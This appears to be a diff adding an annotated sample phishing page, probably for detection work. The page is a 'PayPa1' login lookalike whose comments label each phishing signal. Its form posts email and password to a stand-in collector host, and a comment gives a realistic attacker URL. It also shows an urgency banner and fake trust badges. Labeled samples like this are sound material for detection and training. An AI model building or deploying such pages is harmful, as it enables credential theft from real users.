@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <!-- PHISHING SIGNAL: Title mimics PayPal -->
+  <title>PayPa1 - Send Money, Pay Online or Set Up a Merchant Account</title>
+  <style>
+    *{box-sizing:border-box;margin:0;padding:0;}
+    body{font-family:'PayPal Sans',Arial,sans-serif;background:#f5f5f5;min-height:100vh;display:flex;flex-direction:column;}
+    nav{background:#fff;border-bottom:1px solid #ddd;padding:12px 32px;display:flex;align-items:center;justify-content:space-between;}
+    /* PHISHING SIGNAL: Lookalike PayPal logo text */
+    .pp-logo{font-size:26px;font-weight:900;letter-spacing:-1px;}
+    .pp-logo .pay{color:#253b80;}
+    .pp-logo .pal{color:#179bd7;}
+    .nav-links{display:flex;gap:20px;font-size:14px;}
+    .nav-links a{color:#2c2e2f;text-decoration:none;} .nav-links a:hover{color:#179bd7;}
+    main{flex:1;display:flex;flex-direction:column;align-items:center;padding:48px 20px;}
+    /* PHISHING SIGNAL: Urgency banner mimicking PayPal security alert */
+    .alert-banner{background:#fef3cd;border:1px solid #ffc107;border-radius:6px;padding:14px 18px;font-size:14px;color:#664d03;max-width:420px;width:100%;margin-bottom:20px;display:flex;gap:10px;}
+    .card{background:#fff;border-radius:8px;box-shadow:0 0 0 1px rgba(0,0,0,.1),0 4px 16px rgba(0,0,0,.08);padding:40px 48px;width:100%;max-width:420px;}
+    .card h1{font-size:28px;font-weight:700;color:#2c2e2f;margin-bottom:24px;text-align:center;}
+    .form-input{width:100%;padding:14px;border:1px solid #ced0d4;border-radius:6px;font-size:16px;color:#2c2e2f;outline:none;margin-bottom:16px;}
+    .form-input:focus{border-color:#179bd7;box-shadow:0 0 0 2px rgba(23,155,215,.2);}
+    /* PHISHING SIGNAL: form exfiltrates to attacker domain */
+    .btn-next{width:100%;background:#0070ba;color:#fff;border:none;border-radius:25px;padding:14px;font-size:16px;font-weight:700;cursor:pointer;margin-bottom:20px;}
+    .btn-next:hover{background:#005ea6;}
+    .divider{display:flex;align-items:center;gap:10px;margin:4px 0 20px;font-size:13px;color:#6c7378;}
+    .divider::before,.divider::after{content:'';flex:1;border-top:1px solid #ddd;}
+    .btn-create{width:100%;background:#fff;color:#0070ba;border:2px solid #0070ba;border-radius:25px;padding:13px;font-size:16px;font-weight:700;cursor:pointer;}
+    .btn-create:hover{background:#f0f8ff;}
+    .card-footer{margin-top:20px;font-size:12px;color:#6c7378;text-align:center;}
+    .card-footer a{color:#179bd7;text-decoration:none;}
+    /* PHISHING SIGNAL: Fake security assurance */
+    .trust-badges{display:flex;justify-content:center;gap:16px;margin-top:24px;flex-wrap:wrap;}
+    .badge{font-size:11px;color:#6c7378;display:flex;align-items:center;gap:4px;}
+    footer{background:#fff;border-top:1px solid #ddd;padding:20px;font-size:12px;color:#6c7378;text-align:center;}
+    footer a{color:#6c7378;text-decoration:none;margin:0 8px;} footer a:hover{text-decoration:underline;}
+  </style>
+</head>
+<body>
+  <nav>
+    <!-- PHISHING SIGNAL: Brand "PayPa1" instead of "PayPal" -->
+    <div class="pp-logo"><span class="pay">Pay</span><span class="pal">Pa1</span></div>
+    <div class="nav-links">
+      <a href="#">Personal</a><a href="#">Business</a><a href="#">Help</a>
+    </div>
+  </nav>
+  <main>
+    <!-- PHISHING SIGNAL: Urgency/fear message -->
+    <div class="alert-banner">
+      🔔 <span><strong>Action Required:</strong> Unusual login activity detected. Confirm your identity to restore full access.</span>
+    </div>
+    <div class="card">
+      <h1>Log in to PayPa1</h1>
+      <!--
+        PHISHING SIGNAL: Credentials + payment info sent to attacker server
+        Real phishing: action="https://paypa1-secure.account-verify.com/collect"
+      -->
+      <form action="https://phishing-collector.example.invalid/pp-grab" method="POST">
+        <input class="form-input" type="email" name="email" placeholder="Email address" autocomplete="off"/>
+        <input class="form-input" type="password" name="password" placeholder="Password" autocomplete="off"/>
+        <!-- PHISHING SIGNAL: Hidden trackers -->
+        <input type="hidden" name="campaign_id" value="pp_spoof_2024_v3"/>
+        <input type="hidden" name="threat_level" value="high"/>
+        <button class="btn-next" type="submit">Log In</button>
+      </form>
+      <div class="divider">or</div>
+      <button class="btn-create" type="button">Sign Up</button>
+      <div class="card-footer">
+        <a href="#">Forgot email or password?</a>
+      </div>
+    </div>
+    <!-- PHISHING SIGNAL: Fake trust badges -->
+    <div class="trust-badges">
+      <span class="badge">🔒 256-bit Encryption</span>
+      <span class="badge">✅ PCI-DSS Certified</span>
+      <span class="badge">🛡️ Buyer Protection</span>
+    </div>
+  </main>
+  <footer>
+    <a href="#">Help</a><a href="#">Contact</a><a href="#">Privacy</a><a href="#">Terms</a><a href="#">Fees</a><br/><br/>
+    © 2024 PayPa1, Inc. All rights reserved.
+  </footer>
+</body>
+</html>
